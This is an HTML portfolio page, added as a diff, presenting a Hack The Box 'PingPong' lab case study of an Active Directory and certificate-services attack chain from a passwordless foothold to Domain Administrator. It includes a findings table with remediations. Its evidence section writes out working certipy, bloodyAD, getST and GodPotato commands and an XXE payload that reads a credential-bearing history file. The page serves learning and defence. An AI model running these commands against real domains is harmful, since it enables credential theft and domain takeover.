@@ -1,0 +1,137 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="PingPong (Hack The Box, Insane Windows) case study: ESC13 for a passwordless foothold, cross-forest group abuse to read a gMSA password, JEA XML external entity file read, RBCD into SQL sysadmin, SeImpersonate to SYSTEM, then ESC4 and ESC1 to Domain Administrator.">
+  <title>PingPong case study | ktito254</title>
+  <link rel="stylesheet" href="../assets/css/styles.css">
+  <script src="../assets/js/main.js" defer></script>
+</head>
+<body>
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="wrap nav">
+      <a class="brand" href="../index.html" aria-label="Portfolio home">
+        <span>ktito254<span class="accent">//</span>lab</span>
+      </a>
+      <button class="nav-toggle" type="button" aria-label="Open navigation" aria-controls="nav-links">Menu</button>
+      <ul class="nav-links" id="nav-links">
+        <li><a href="../index.html">Home</a></li>
+        <li><a href="pingpong.html" aria-current="page">Case studies</a></li>
+        <li><a href="../index.html#approach">Approach</a></li>
+        <li><a href="../design-system/htb-portfolio/preview.html">Design system</a></li>
+      </ul>
+    </div>
+  </header>
+  <main id="main">
+    <section class="hero">
+      <div class="wrap">
+        <p class="breadcrumb"><a href="../index.html">Home</a> / Case studies / PingPong</p>
+        <p class="eyebrow">Hack The Box, authorized lab engagement</p>
+        <h1>PingPong <span class="glow">/ Insane Windows</span></h1>
+        <p class="lede">Two forests, one trust, and not a single software bug. A certificate template granted a group membership through an issuance policy. A privileged group in the second forest let any authenticated user add themselves, and one scope change let it accept a foreign account, which exposed a managed service account password. The endpoint that ran as that account parsed XML, and its own shell history held the next credential. From there delegation reached SQL sysadmin, impersonation reached SYSTEM, and template write access turned a smart card template into a Domain Administrator certificate.</p>
+        <div class="btn-row">
+          <a class="btn btn-primary" href="../docs/pingpong-writeup.md">Technical writeup</a>
+          <a class="btn btn-secondary" href="../docs/pingpong-poc.py">Proof of concept</a>
+          <a class="btn btn-secondary" href="../docs/pingpong-assessment-report.md">Stakeholder report</a>
+        </div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">01 / Result</p>
+          <h2>What was achieved</h2>
+        </div>
+        <div class="grid grid-3">
+          <article class="card"><h3>Passwordless foothold</h3><p>Enrolled on a template whose issuance policy carries a group link (ESC13). PKINIT with the certificate returned a TGT for the starting user without touching the account password.</p><span class="tag good">foothold</span></article>
+          <article class="card"><h3>Credential from the trust</h3><p>Sat a foreign principal in a privileged group after a scope change, read the managed service account password across the forest, derived its AES256 key and authenticated as the service account.</p><span class="tag hot">gMSA</span></article>
+          <article class="card"><h3>Domain Administrator</h3><p>RBCD reached SQL sysadmin, impersonation reached SYSTEM, and template write access produced a certificate carrying the Administrator SID, which signed in as the domain administrator.</p><span class="tag hot">user + root</span></article>
+        </div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">02 / Attack chain</p>
+          <h2>How the box fell</h2>
+          <p>Public writeups supplied the route. Every step was re-executed and verified against the assigned lab host.</p>
+        </div>
+        <ol class="steps">
+          <li class="step"><strong>Map two forests</strong><span>The assigned host is the first controller. The directory names a second forest on a network the attack host does not route to, so the first controller is the only path to it.</span></li>
+          <li class="step"><strong>Enroll without a password</strong><span>Certificate Services publishes a template with an issuance policy linked to a group. Enrollment as the starting user returns a certificate, and PKINIT turns it into a TGT. NTLM is disabled here, so Kerberos carries every later step.</span></li>
+          <li class="step"><strong>Change the group scope</strong><span>The privileged group granted authenticated users validated write to self-membership. Adding a foreign account failed because the group was Global. Setting it to Domain Local let the write create a foreign security principal inside the other forest.</span></li>
+          <li class="step"><strong>Read the managed password</strong><span>As a member of the reader group, the managed password blob is readable over the trust. It rotates between reads, so the blob, the derived AES256 key and the TGT request are one action.</span></li>
+          <li class="step"><strong>Parse XML as the service account</strong><span>The JEA endpoint runs as the managed service account in ConstrainedLanguage with only built in commands. An XML external entity is still resolved, which reads the account's PowerShell history and the credential stored there.</span></li>
+          <li class="step"><strong>Delegate into SQL</strong><span>The recovered account can write resource based constrained delegation on a service account. Pointing it at a controlled principal and impersonating a SQL login returns a ticket with sysadmin on the second controller.</span></li>
+          <li class="step"><strong>Take SYSTEM, then the forest</strong><span>The SQL service account holds impersonation privilege, so GodPotato runs a batch as SYSTEM and adds the recovered account to local administrators. A fresh logon resets a pong user who sits in the CA manager group, and template write access finishes the job.</span></li>
+        </ol>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">03 / Findings</p>
+          <h2>Weaknesses and fixes</h2>
+        </div>
+        <table>
+          <thead><tr><th>Finding</th><th>Severity</th><th>Remediation</th></tr></thead>
+          <tbody>
+            <tr><td>Template issuance policy linked to a group, enrollable without approval (ESC13)</td><td class="sev high">High</td><td>Treat issuance policies as privilege grants and restrict enrollment to named principals.</td></tr>
+            <tr><td>Privileged group grants authenticated users validated write to self-membership</td><td class="sev critical">Critical</td><td>Remove the ACE. Membership of a password reader group is the credential.</td></tr>
+            <tr><td>Group scope could be changed and a foreign principal seated without monitoring</td><td class="sev high">High</td><td>Require approval for scope changes and alert on foreign principals in privileged groups.</td></tr>
+            <tr><td>Managed password readable across the trust by a self-serviceable group</td><td class="sev critical">Critical</td><td>Scope retrieval to hosts and keep reader groups small.</td></tr>
+            <tr><td>JEA endpoint resolves XML external entities in ConstrainedLanguage</td><td class="sev high">High</td><td>Disable DTD processing and run the endpoint with no access to sensitive files.</td></tr>
+            <tr><td>Service account credential kept in PowerShell history</td><td class="sev high">High</td><td>Clear history on service profiles and keep credentials out of interactive commands.</td></tr>
+            <tr><td>Delegation attribute writable by a delegated admin group, impersonation right on the SQL service</td><td class="sev critical">Critical</td><td>Remove write on delegation attributes and avoid impersonation rights for SQL where possible.</td></tr>
+            <tr><td>CA managers can rewrite template attributes and enroll with an arbitrary subject and SID</td><td class="sev critical">Critical</td><td>Template write access is CA compromise. Restrict the group and alert on name flag changes.</td></tr>
+          </tbody>
+        </table>
+        <div class="callout"><p>Defensive lesson: no step needed an exploit. A template granted a group link, a group granted self-membership, a scope change granted cross-forest membership, a parser granted file read, a delegation attribute granted SQL privilege, and template write access granted the certificate authority. Each control was permissive in a way that looked harmless on its own.</p></div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">04 / Evidence</p>
+          <h2>Key commands</h2>
+        </div>
+        <pre><code># ESC13: enrollment without the account password, then PKINIT
+certipy req -k -no-pass -target dc1.ping.htb -dc-ip $T \
+  -template TemporaryWinRM -ca ping-DC1-CA -pfx c.roberts.pfx
+certipy auth -pfx c.roberts.pfx -dc-ip $T -domain ping.htb -username c.roberts
+
+# a Global group cannot hold a foreign principal; Domain Local can
+groupType: -2147483646  -&gt;  -2147483644
+member: + CN=c.roberts,CN=Users,DC=ping,DC=htb
+
+# gMSA key: UTF-16LE material, realm + host + lowercase SPN salt, AES256
+material = blob[cur_off:cur_off+256].decode("utf-16-le", "replace").encode("utf-8")
+salt     = "PONG.HTBhost" + "pong_gmsa.pong.htb"
+key      = pbkdf2_hmac("sha1", material, salt, 4096, 32)
+
+# ConstrainedLanguage still resolves external entities
+&lt;!DOCTYPE root [&lt;!ENTITY x SYSTEM "file:///C:/Users/Pong_gMSA$/AppData/Roaming/Microsoft/Windows/PowerShell/PSReadLine/ConsoleHost_history.txt"&gt;]&gt;
+
+# delegation into SQL, then impersonation on the service account
+bloodyAD --host dc2.pong.htb -d pong.htb -u c.carlssen -k add rbcd 'CN=svc_sql,OU=Service Accounts,DC=pong,DC=htb' 'Pong_gMSA$'
+getST.py -spn mssqlsvc/dc2.pong.htb -impersonate c.adam -dc-ip dc2.pong.htb -k -no-pass 'pong.htb/Pong_gMSA$'
+
+# GodPotato takes ONE command line token, or it opens an empty shell
+gp.exe -cmd C:\ProgramData\add-admin.cmd
+
+# ESC4 then ESC1: enrollee supplied subject, Administrator SID in the request
+bloodyAD --host dc1.ping.htb -d ping.htb -u R.Martinelli -k \
+  set object 'CN=SmartcardAuthentication,CN=Certificate Templates,CN=Public Key Services,CN=Services,DC=ping,DC=htb' \
+  msPKI-Certificate-Name-Flag -v 1
+certipy req -k -no-pass -target dc1.ping.htb -dc-ip $T -ca ping-DC1-CA \
+  -template SmartcardAuthentication -upn Administrator@ping.htb -sid S-1-5-21-750635624-2058721901-1932338391-500 \
+  -pfx administrator.pfx</code></pre>
+        <p class="lede" style="margin-top:1.5rem">Full detail is in the <a href="../docs/pingpong-writeup.md">technical writeup</a> and <a href="../docs/pingpong-poc.py">PoC</a>.</p>
+      </div>
+    </section>
+  </main>
+  <footer class="site-footer"><div class="wrap"><span>PingPong case study, ktito254</span><span>Authorized lab work only</span></div></footer>
+</body>
+</html>
